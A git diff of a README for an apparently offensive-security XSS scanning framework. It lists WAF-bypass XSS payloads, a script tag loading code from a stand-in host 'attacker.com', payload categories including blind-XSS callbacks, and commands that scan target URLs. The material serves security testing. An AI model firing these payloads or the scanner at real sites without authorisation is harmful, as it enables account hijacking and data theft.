@@ -14,25 +14,27 @@ A unified XSS testing framework that combines the features of:
 | **dalfox** (hahwul/dalfox) | Reflected/DOM/static analysis, context-based payload selection |
 | **PortSwigger XSS Cheat Sheet** | Context-categorized payloads (HTML, attribute, JS, CSS, URL, SVG, polyglot, bypass, OOB) |
 
-## WAF Bypass & XSS Payloads —
+## WAF Bypass & XSS Payloads
 
-**WAF Bypass Payloads (`payloads/cheatsheet.py` → `BYPASS_PAYLOADS`):**
+Yes, the tool comes with WAF bypass and XSS payloads:
+
+**WAF Bypass Payloads:**
 - Case variation: `<ScrIpt>alert(1)</ScrIpt>`
 - Escape obfuscation: `<script>ale\\rt(1)</script>`
 - Hex encoding: `<script>al\\x65rt(1)</script>`
 - Comma bypass: `<script>a,l,e,r,t,(,1,)</script>`
 - String concat eval: `<script>eval('al'+'ert(1)')</script>`
 - Bracket access: `<script>top['ale'+'rt'](1)</script>`
-- Encoded script tag: `<%2573cript>alert(1)</%2573cript>`
+- URL encoded script tag: `<%2573cript>alert(1)</%2573cript>`
 - External script src: `<script src=//attacker.com/xss.js>`
 
 **XSS Payload Categories:**
-- HTML injection: `<script>`, `<body onload>`, `<iframe>`, `<details open ontoggle>`, `<audio onerror>`
-- Attribute injection: `onmouseover`, `autofocus onfocus`, `onclick`, `onload`, `onerror`
-- JavaScript context: `'-alert(1)-'`, `\");alert(1);//`, template injections `${alert(1)}`
-- CSS injection: `@import`, `<link rel=stylesheet>`, `background:url('javascript:...')`
-- URL injection: `javascript:`, `data:text/html`, `vbscript:`
-- SVG injection: `<svg onload>`, `<animate onbegin>`, `<foreignObject>` XSS
+- HTML: `<script>`, `<body onload>`, `<iframe>`, `<details open ontoggle>`, `<audio onerror>`
+- Attribute: `onmouseover`, `autofocus onfocus`, `onclick`, `onload`, `onerror`
+- JavaScript context: `'-alert(1)-'`, `");alert(1);//`, `${alert(1)}`
+- CSS: `@import`, `<link rel=stylesheet>`, `background:url('javascript:...')`
+- URL: `javascript:`, `data:text/html`, `vbscript:`
+- SVG: `<svg onload>`, `<animate onbegin>`, `<foreignObject>` XSS
 - Polyglots: multi-context working payloads
 - OOB / Blind XSS: callback-based beacons (xsshunter-express style)
 
@@ -47,29 +49,35 @@ Requires: `requests`, `beautifulsoup4`, `lxml`, `colorama`, `tqdm`, `python-date
 
 ## Usage
 
-Full pipeline (crawl → reflected scan → DOM scan → OOB scan):
+**Simplest run (everything in one command):**
 
 ```bash
-python main.py -u "https://target.com/search?q=test" --crawl --scan --dom --oob
+python main.py -u "https://target.com/page?id=1" --all
 ```
 
-POST data:
+**Scan only reflected/stored XSS:**
+
+```bash
+python main.py -u "https://target.com/page?id=1" --scan
+```
+
+**With POST data:**
 
 ```bash
 python main.py -u "https://target.com/comment" --data "name=test&comment=hello" --scan
 ```
 
-With cookies and proxy (Burp Suite):
+**With cookies and proxy (Burp Suite):**
 
 ```bash
 python main.py -u "https://target.com/page" --cookie "session=abc123" \
   --header "X-Forwarded-For: 127.0.0.1" --proxy http://127.0.0.1:8080 --scan
 ```
 
-Start out-of-band (XSS Hunter) callback server:
+**Start out-of-band (XSS Hunter) callback server:**
 
 ```bash
-python main.py --oob-server --oob-host 0.0.0.0 --oob-port 8888
+python main.py --oob-server --oob-port 8888
 ```
 
 ## Output
